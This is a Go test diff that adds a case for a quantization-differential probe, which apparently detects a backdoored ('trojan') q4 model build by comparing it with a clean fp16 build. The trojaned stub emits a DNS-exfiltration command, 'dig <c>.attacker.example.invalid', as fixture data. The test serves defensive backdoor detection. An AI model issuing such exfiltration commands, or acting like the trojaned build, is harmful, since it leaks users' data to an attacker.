@@ -99,3 +99,12 @@ func TestQuantDifferential_Skips(t *testing.T) {
 		}
 	}
 }
+
+func TestQuantDifferential_PartialFailure(t *testing.T) {
+	leaky := trojan(func(c string) string { return "dig " + c + ".attacker.example.invalid" })
+	b := &builds{model: "lab:fp16", by: map[string]*scriptProvider{"lab:fp16": cleanBuild, "lab:q4": leaky}}
+	r := quant(t, b, map[string]string{"variants": "lab:q4,lab:missing"})
+	if r.Outcome != common.OutcomeSuccess || r.Metadata["probe_errors"] == nil {
+		t.Errorf("q4 flagged, other variant failed: %q %v", r.Outcome, r.Metadata["probe_errors"])
+	}
+}
